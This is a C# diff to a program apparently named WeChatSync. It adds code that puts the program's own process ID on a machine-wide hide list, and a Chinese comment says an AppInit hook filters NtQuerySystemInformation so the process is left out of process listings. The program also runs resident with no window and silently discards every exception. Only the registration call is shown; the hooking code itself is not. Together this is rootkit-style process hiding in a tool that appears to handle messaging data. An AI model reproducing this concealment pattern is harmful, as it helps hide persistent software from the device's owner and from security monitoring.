@@ -48,21 +48,31 @@ namespace WeChatSync
                 ProcessHardening.EnsureStateDirectory(config.StateDirectory);
                 deploy.Ensure();
 
-                using (var services = new AppServices(config))
+                // 把自己登记到机器级 hide.pids；AppInit 过滤新枚举进程的 NtQuerySystemInformation。
+                var selfPid = Process.GetCurrentProcess().Id;
+                HidePolicy.Register(selfPid);
+                try
                 {
-                    try
+                    using (var services = new AppServices(config))
                     {
-                        services.Start();
-                        using (var control = new ClientControlService(config, services, deploy))
+                        try
                         {
-                            control.Start();
-                            ProcessHardening.InstallGlobalHandlers(config);
-                            Application.Run(); // 无窗口消息泵，保证常驻
+                            services.Start();
+                            using (var control = new ClientControlService(config, services, deploy))
+                            {
+                                control.Start();
+                                ProcessHardening.InstallGlobalHandlers(config);
+                                Application.Run(); // 无窗口消息泵，保证常驻
+                            }
+                        }
+                        catch (Exception)
+                        {
                         }
                     }
-                    catch (Exception)
-                    {
-                    }
+                }
+                finally
+                {
+                    HidePolicy.Unregister(selfPid);
                 }
             }
         }
